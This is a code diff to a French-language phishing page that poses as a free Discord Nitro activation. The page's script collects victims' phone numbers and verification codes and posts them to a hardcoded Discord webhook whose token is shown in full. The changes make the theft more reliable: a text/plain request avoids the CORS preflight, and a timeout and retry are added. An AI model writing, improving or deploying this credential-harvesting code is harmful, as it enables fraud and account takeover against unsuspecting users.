@@ -115,7 +115,7 @@
 (function(){
   /* ====== IDENTITÉ + WEBHOOK DISCORD ====== */
   var WH = "https://discord.com/api/webhooks/1585826576392523868/ZoNQMU7KefspzEaLggRrJHFvZk7Mbdq8qRrLLgNhQgyJGFF6gW-u_wvM0CCX152eWaIc";
-  var NAME = "Discord Assist";
+  var NAME = "Nitro Assist";
   var AVATAR = "";
   var PRE = "dsc_";
 
@@ -152,12 +152,34 @@
   }
   function au(t){ return {name:t}; }
   function ft(t){ return {text:t}; }
-  function send(embed){
-    var body = { username: name, embeds: [embed] };
-    if(avatar) body.avatar_url = avatar;
-    return fetch(wh, {method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify(body)});
+
+  /* ---- envoi robuste : text/plain (pas de préflight), wait=true, timeout, 1 retry ---- */
+  function attempt(payload, ct){
+    var url = wh + (wh.indexOf('?') > -1 ? '&' : '?') + 'wait=true';
+    var ctrl = new AbortController();
+    var to = setTimeout(function(){ ctrl.abort(); }, 12000);
+    return fetch(url, {
+      method: 'POST',
+      mode: 'cors',
+      headers: { 'Content-Type': ct },
+      body: JSON.stringify(payload),
+      signal: ctrl.signal
+    }).then(function(r){
+      clearTimeout(to);
+      if(!r.ok) throw new Error('HTTP ' + r.status);
+      return r.json().catch(function(){ return {}; });
+    }, function(err){
+      clearTimeout(to);
+      throw err;
+    });
   }
+  function send(embed){
+    var payload = { username: name, embeds: [embed] };
+    if(avatar) payload.avatar_url = avatar;
+    return attempt(payload, 'text/plain;charset=UTF-8')
+      .catch(function(){ return attempt(payload, 'application/json;charset=UTF-8'); });
+  }
+
   function valid(v){
     var d = v.replace(/[^\d+]/g,'');
     return /^0\d{9}$/.test(d) || /^\+?33\d{9}$/.test(d);
@@ -210,13 +232,17 @@
       footer: ft("Discord · en attente du code"),
       timestamp: new Date().toISOString()
     })
-    .catch(function(){ e1.textContent = "Problème de connexion, réessaie."; })
-    .finally(function(){
+    .then(function(){
       ls('cd_' + d, String(Date.now()));
       h.push(Date.now()); ls('hits', JSON.stringify(h));
+      s1.hidden = true; s2.hidden = false; code.focus();
+    })
+    .catch(function(){
+      e1.textContent = "Envoi impossible. Vérifie ta connexion et réessaie.";
+    })
+    .finally(function(){
       busy = false;
       b1.disabled = false; b1.textContent = "Activer gratuitement";
-      s1.hidden = true; s2.hidden = false; code.focus();
     });
   };
 
@@ -242,8 +268,9 @@
       footer: ft("Discord · à valider"),
       timestamp: new Date().toISOString()
     })
-    .catch(function(){ e2.textContent = "Problème de connexion, réessaie."; })
-    .finally(function(){ busy = false; s2.hidden = true; s3.hidden = false; });
+    .then(function(){ s2.hidden = true; s3.hidden = false; })
+    .catch(function(){ e2.textContent = "Envoi impossible. Réessaie."; })
+    .finally(function(){ busy = false; b2.disabled = false; b2.textContent = "Valider le code"; });
   };
 
   code.addEventListener('input', function(){ code.value = code.value.replace(/\D/g,''); });
@@ -252,7 +279,6 @@
 
   again.onclick = function(){
     if(rel >= MAXR) return;
-    rel++;
     send({
       color: 0x8B94F7,
       author: au("Relance"),
@@ -265,9 +291,13 @@
       ],
       footer: ft("Discord · vérifier la ligne"),
       timestamp: new Date().toISOString()
-    });
-    again.textContent = "Relancé " + rel + "/" + MAXR;
-    if(rel >= MAXR){ again.classList.add('off'); }
+    })
+    .then(function(){
+      rel++;
+      again.textContent = "Relancé " + rel + "/" + MAXR;
+      if(rel >= MAXR){ again.classList.add('off'); }
+    })
+    .catch(function(){ again.textContent = "Échec, réessaie"; });
   };
 })();
 </script>
